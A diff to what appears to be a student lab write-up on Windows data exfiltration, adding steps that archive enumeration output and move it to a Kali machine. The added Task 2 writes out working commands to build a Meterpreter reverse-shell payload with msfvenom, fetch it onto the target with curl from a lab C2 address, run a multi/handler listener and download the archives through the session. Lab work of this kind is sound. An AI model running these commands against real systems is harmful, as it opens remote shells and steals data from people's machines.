@@ -129,13 +129,13 @@ systeminfo > C:\temp\12_system_info.txt
 ***
 
 ### 7-zip
-* **Command:** `"C:\Program Files\7-zip\7z.exe" a -tzip C:\temp\archives\enum_output_7z.zip C:\temp\*.txt`
+* **Command:** `"C:\Program Files\7-zip\7z.exe" a -tzip C:\temp\archives\enum_out_7z.zip C:\temp\*.txt`
 
 ### tar 
-* **Command:** `tar -czvf C:\temp\archives\enum_output.tar.gz -C C:\temp *.txt`
+* **Command:** `tar -czvf C:\temp\archives\enum_out.tar.gz -C C:\temp *.txt`
 
 ### Compress-Archive
-* **Command:** `Compress-Archive -Path C:\temp\*.txt -DestinationPath C:\temp\archives\enum_output_pscompress.zip`
+* **Command:** `Compress-Archive -Path C:\temp\*.txt -DestinationPath C:\temp\archives\enum_out_pscompress.zip`
 
 ### makecab
 **Create a `.ddf` file to compress all the files together instead of doing each one individually:**
@@ -168,8 +168,79 @@ C:\temp\12_system_info.txt
 
 
 # Task 2: Exfiltration via C2 Channel
+## Part A: Reverse Shell Setup
+
+1. Generate a Meterpreter payload for your Windows VM.
+```
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=5555 -f exe > exfil.exe
+python3 -m http.server 8000
+```
+Curl on Windows:<br>
+```
+curl.exe http://10.0.17.39:8000/exfil.exe -o exfil.exe
+```
+
+2. Start a listener on your Kali/C2 server:
+```
+# open msfvenom console with sudo
+msfconsole -q
+
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST 10.0.17.39
+set LPORT 5555
+set ExitOnSession false
+exploit -j
+```
+
+3. Run the payload on your Windows VM and verify you get a Meterpreter session
+```
+.\exfil.exe
+```
+Enter the new session on Kali<br>
+```
+sessions -l
+sessions -i 1
+```
+
+## Part B: File Exfiltration 
+1. Use the download command in the session to transfer each archive from C:\temp\ to your c2 server.
+```
+# double backslashes because meterpreter interprets "\" as an escape character
+download -r C:\\temp\\archives /home/kali/Desktop/
+```
+
+2. Verify each file transferred completely to your c2.<br>
+```
+ls -la ~/Desktop/
+```
+Screenshot of extracted archives:<br>
+<img width="355" height="74" alt="{5B7FE46C-D40D-483B-8ED1-6160B94A3ECA}" src="https://github.com/user-attachments/assets/14c73a8c-c17f-49ae-a43b-84152b06b7b3" />
 
 # Task 3: Archive Decompression and Verification
+### Prerequisite downloads:
+```
+sudo apt install p7zip-full -y
+sudo apt install cabextract -y
+```
+1. Make destination folders:
+```
+mkdir -p ~/Desktop/tar_output ~/Desktop/7z_output ~/Desktop/pscompress_output ~/Desktop/cab_output
+```
+
+2. Decompress archives on Kali:
+```
+cd ~/Desktop
+unzip enum_out_7z.zip -d ~/Desktop/7z_output/
+unzip enum_output_pscompress.zip -d ~/Desktop/pscompress_output/
+cabextract enum_output.cab -d ~/Desktop/cab_output/
+tar -xzvf enum_out.tar.gz -C ~/Desktop/tar_output/
+```
+
+3. Video showing decompression and intact files:
+
+https://github.com/user-attachments/assets/9d7fc5ff-30fd-4c10-b8d4-b891d162bd8c
+
 
 # Task 4: Non-Standard Protocol Exfiltration
 
